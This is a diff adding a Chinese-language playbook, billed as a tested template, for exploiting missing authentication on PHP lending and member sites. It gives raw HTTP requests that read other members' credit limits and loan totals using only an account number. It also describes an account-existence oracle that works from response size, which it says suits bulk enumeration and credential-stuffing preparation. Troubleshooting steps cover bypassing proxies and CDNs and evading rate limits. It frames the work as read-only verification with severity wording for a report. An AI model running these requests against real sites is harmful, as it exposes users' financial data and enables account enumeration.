@@ -1,0 +1,99 @@
+# PHP 借贷/资金盘会员站 /ajax.php act 面无鉴权（实测样板）
+
+## 0. 目标形态
+- PHP 站，所有业务查询收敛在 `/ajax.php?act=<动作>`；
+- 会员身份靠 `member_no`（形如 `<站码>+数字`，如 xam888888）；
+- 前端表单只要求填"会员账号"，服务端**不校验 session / cookie / Referer**；
+- 同族入口：`/jiekuan.php`（借款）、`/huankuan.php`（还款）、`/jilu.php?user_name=`（借还记录）、`/ajax.php?act=vip`（等级/额度）。
+
+## 1. 前置
+- 目标 80/443 可达（无 CDN 时直连；有 CDN/解析异常用 `--resolve <域名>:443:<源站IP>`）；
+- 零账号 / 零 Cookie / 零 Token / 无验证码；
+- 执行机若有系统代理：`curl --noproxy '*'`（必须，否则代理页造出假 200 假 JSON）；
+- 请求串行 ≥2s，只发只读动作。
+
+## 2. 主请求：跨会员额度与借还款汇总
+
+```
+POST /ajax.php?act=chaxun HTTP/2
+Host: <host>
+Content-Type: application/x-www-form-urlencoded
+
+member_no=<已知存在账号>&act=chaxun
+```
+
+实测响应（200，Content-Length 297）：
+
+```json
+{"status":1,"data":{"now_can_tj":0,"status":1,"zr_quota":"0.00","dz_quota":"0.00",
+"totalborrow":"0.00","can_max_borrow":"0.00","now_can_borrow":"0.00",
+"cerrent_borrow":"0.00","username":"XAM888888","total_borrow":"0.00","total_return":"0.00"},
+"jie_url":"/jiekuan.php","huan_url":"/huankuan.php"}
+```
+
+字段语义：
+- `zr_quota` 真人信用额度、`dz_quota` 电子额度
+- `can_max_borrow` 最大可借、`now_can_borrow` 当前可借、`cerrent_borrow` 当前借款
+- `total_borrow` 总借款、`total_return` 总还款、`totalborrow` 汇总
+- `username` 回显会员账号（大写化），`jie_url/huan_url` 给出下一步入口
+
+这些都是"他人在该站的资金/信用数据"，与请求者会话无任何绑定。
+
+## 3. 账号存在性预言机（校准态）
+
+```
+POST /ajax.php?act=chaxun HTTP/2
+Content-Type: application/x-www-form-urlencoded
+
+member_no=<编造账号>&act=chaxun
+```
+
+实测：无论 xam123456 / xam000001 / xam999999 / 100001 / 100002 / 888888 / a123456，均为
+
+```
+HTTP/2 200
+Content-Length: 81
+{"status":2,"msg":"请输入正确的会员账号"}
+```
+
+且 body sha256 前缀恒为 `6bee76d36323`（字节级一致）。
+
+二分判据：
+
+| 状态 | HTTP | Content-Length | body |
+|---|---|---|---|
+| 账号存在 | 200 | ≈297 | `status:1` + data 额度字段 |
+| 账号不存在 | 200 | 81 | `status:2` + "请输入正确的会员账号" |
+
+⇒ 可作批量会员账号枚举 / 撞库前置（账号命名规律强，先从一个已知账号反推前缀+位数）。
+
+## 4. 同族未鉴权旁证（证明不是单接口疏漏）
+
+```
+POST /ajax.php?act=vip HTTP/2
+Content-Type: application/x-www-form-urlencoded
+
+member_no=<账号>&p=1&act=vip
+```
+
+→ 200 / 116B：`{"msg":"您的真人信用等级是:0级，真人借款额度：0"}`
+
+```
+GET /jilu.php?user_name=<账号> HTTP/2
+```
+
+→ 200 / 8815B，服务端渲染 "总记录：0"（借还款记录表，同样零鉴权按账号读）。
+
+## 5. 判据与失败排查
+- 判据：有效账号 200 + `status:1` + 十余个额度/借还款字段；非存在账号 200 + `status:2` + 固定提示；两态体积差 >200B 且字节稳定。
+- 失败常见原因：
+  1. 走了系统代理 → 全账号同态（代理页/挑战页假 200）；改用 `--noproxy '*'`。
+  2. DNS/CDN 把域名指到别处 → `--resolve` 钉源站 IP。
+  3. `act` 只放 body 而实现只读 query → query 与 body 同时带上。
+  4. 不知道账号格式 → 从首页/登录页文案拿正控账号，先用一个真账号做基线。
+  5. 频控 → 串行 ≥2s，429 退避 60s。
+
+## 6. 边界与定性
+- 只读验证；**不要**调用 `/jiekuan.php`、`/huankuan.php` 等提交类动作，会改资金状态。
+- 返回体不含真实姓名 / 手机号 / 银行卡 / 密码 ⇒ 定 medium（跨用户金融数据非预期读取 + 稳定账号枚举面），不要写成 PII 批量泄露。
+- 报告用语建议：broken access control / BFLA-lite —— 业务接口以"账号"为唯一凭据、无会话绑定。
